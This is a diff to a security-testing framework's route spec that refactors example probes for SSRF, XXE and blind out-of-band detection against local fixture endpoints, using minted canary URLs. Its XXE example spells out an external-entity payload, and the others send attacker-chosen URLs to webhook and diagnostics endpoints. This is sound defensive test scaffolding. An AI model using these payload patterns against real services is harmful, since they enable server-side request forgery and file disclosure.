@@ -23,28 +23,26 @@ export const spec: RouteRow = {
   modes: [
     {
       spec: 'oob_custody ssrf | oobCanary | probe ? afterRead',
-      ex: `const create = url => kovo.http(a.id, 'POST /fixture-b/webhooks', { json: { url } })
-const deliver = async r =>
-  kovo.bind({ afterRead: await kovo.http(a.id, 'POST /fixture-b/webhooks/' + (await r.json()).id + '/deliver') })
-const control = await create(kovo.mint('oobCanary', { carrier: 'inert' }))
-kovo.bind({ control })
-await deliver(control)
-const probe = await create(kovo.mint('oobCanary'))
-kovo.bind({ probe })
-await deliver(probe)`,
+      ex: `const create = url => a.fetch('/fixture-b/webhooks', { method: 'POST', json: { url } })
+const deliver = async r => a.fetch('/fixture-b/webhooks/' + (await r.json()).id + '/deliver', { method: 'POST' })
+const control = await kovo.control(() => create(kovo.mint('oobCanary', { carrier: 'inert' })))
+await kovo.control('afterRead', () => deliver(control))
+let made
+await kovo.probe(async () => (made = await create(kovo.mint('oobCanary'))), { after: () => deliver(made) })`,
     },
     {
       spec: 'oob_custody_xxe xxe | oobCanary | probe ? afterRead',
       ex: `const doc = url => '<?xml version="1.0"?><!DOCTYPE r [<!ENTITY e SYSTEM "' + url + '">]><r>&e;</r>'
-const post = url => kovo.http(a.id, 'POST /fixture-b/import', { headers: { 'Content-Type': 'application/xml' }, body: doc(url) })
-kovo.bind({ control: await post(kovo.mint('oobCanary', { carrier: 'inert' })) })
-kovo.bind({ probe: await post(kovo.mint('oobCanary')) })`,
+const post = url =>
+  a.fetch('/fixture-b/import', { method: 'POST', headers: { 'Content-Type': 'application/xml' }, body: doc(url) })
+await kovo.control(() => post(kovo.mint('oobCanary', { carrier: 'inert' })))
+await kovo.probe(() => post(kovo.mint('oobCanary')))`,
     },
     {
       spec: 'oob_custody_blind_oob blind_oob | oobCanary | probe ? afterRead',
-      ex: `const post = target => kovo.http(a.id, 'POST /fixture-b/diagnostics', { json: { target } })
-kovo.bind({ control: await post(kovo.mint('oobCanary', { carrier: 'inert' })) })
-kovo.bind({ probe: await post(kovo.mint('oobCanary')) })`,
+      ex: `const post = target => a.fetch('/fixture-b/diagnostics', { method: 'POST', json: { target } })
+await kovo.control(() => post(kovo.mint('oobCanary', { carrier: 'inert' })))
+await kovo.probe(() => post(kovo.mint('oobCanary')))`,
     },
   ],
 }
